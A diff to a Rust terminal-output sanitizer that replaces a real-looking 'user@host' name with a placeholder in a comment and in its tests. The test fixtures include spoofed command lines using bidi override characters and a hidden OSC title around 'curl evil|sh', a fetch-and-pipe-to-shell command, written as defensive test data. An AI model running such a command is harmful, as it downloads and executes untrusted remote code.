@@ -411,7 +411,7 @@ fn is_terminal_chrome(line: &str) -> bool {
     if trimmed.contains(" │ ") && (trimmed.contains('@') || trimmed.contains("tokens") || trimmed.contains("ctx")) {
         return true;
     }
-    // Bare `user@host` terminal/TUI prompt line (e.g. `Tsu@Aoba`).
+    // Bare `user@host` terminal/TUI prompt line.
     if !trimmed.contains(' ')
         && let Some((user, host)) = trimmed.split_once('@')
         && !user.is_empty()
@@ -630,8 +630,8 @@ mod tests {
             "\x1b]0;hidden title\x07git status \u{202e};curl evil|sh #\n",
             "שלום; curl evil|sh #שלום; git status\n",
             "line1\u{2028}line2\n",
-            "Tsu@Aoba ~/chat │ 140k/200k tokens │ gemini-4-neon\n",
-            "Tsu@Aoba\n",
+            "user@host ~/chat │ 140k/200k tokens │ gemini-4-neon\n",
+            "user@host\n",
             "❯\n",
         );
         let lines = clean_capture(raw, 8);
@@ -645,7 +645,7 @@ mod tests {
         assert!(!lines[4].contains('\u{200e}'));
         assert_eq!(lines[5], "line1");
         assert_eq!(lines[6], "line2");
-        assert!(lines.iter().all(|l| !l.contains("Tsu@Aoba")
+        assert!(lines.iter().all(|l| !l.contains("user@host")
             && !l.contains("hidden title")
             && !l.contains("unclosed osc")
             && !l.contains("c1 osc")
